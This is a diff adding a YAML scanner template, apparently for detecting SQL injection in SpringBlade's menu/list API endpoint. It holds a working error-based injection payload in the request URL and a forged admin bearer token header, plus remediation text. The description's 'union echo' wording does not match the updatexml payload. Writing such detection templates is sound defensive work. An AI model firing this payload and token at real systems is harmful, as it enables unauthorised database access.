@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0528
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /api/blade-system/menu/list?updatexml(1,concat(0x7e,md5(1),0x7e),1)=1
+    Headers: 'Blade-Auth: bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ0ZW5hbnRfaWQiOiIwMDAwMDAiLCJ1c2VyX25hbWUiOiJhZG1pbiJ9.x'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求：按判定依据发送注入/探测载荷
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: c4ca4238a0b923820dcc509a6f75849b
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: BladeX
+Lang:
+  - java
+Tech:
+  - bladex
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: SpringBlade系统 menu/list SQL注入（md5回显）
+    Description: |-
+      SpringBlade的 /api/blade-system/menu/list 接口存在SQL注入漏洞。
+      注入 md5(1) 标记的回显向量（union 回显标记），响应命中 md5("1")=c4ca4238a0b923820dcc509a6f75849b 即判定；只回显常量标记。
+      接口需鉴权、自定义错误页吞掉回显或后端非 MySQL（无 md5 函数）时漏报。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置（注入类轮换数据库凭据、文件读取类排查敏感文件是否泄露、命令执行类排查失陷迹象）。
+    AffectedProducts: SpringBlade
+  en:
+    Name: SpringBlade SQL Injection (Union Echo)
+    Description: |-
+      The /api/blade-system/menu/list endpoint of SpringBlade is affected.
+      Echoes an md5(1) marker (union echo marker); a response containing c4ca4238a0b923820dcc509a6f75849b confirms it. Only a constant marker is echoed.
+      Misses on authenticated endpoints, swallowed errors, or non-MySQL backends without md5().
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation to the endpoint; remediate by vulnerability type after a hit.
+    AffectedProducts: SpringBlade
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
